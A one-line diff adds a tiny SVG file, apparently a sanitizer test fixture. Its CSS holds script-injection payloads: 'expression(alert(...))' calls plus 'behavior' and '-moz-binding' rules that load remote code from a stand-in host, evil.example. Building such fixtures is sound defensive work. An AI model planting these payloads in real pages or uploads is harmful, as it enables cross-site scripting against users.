@@ -1,0 +1,1 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><style>path { width: expression(alert(12)); behavior: url(http://evil.example/x.htc); -moz-binding: url(http://evil.example/x.xml#b); }</style><path style="width:expression(alert(13))" d="M0 0h10v10H0z"/></svg>
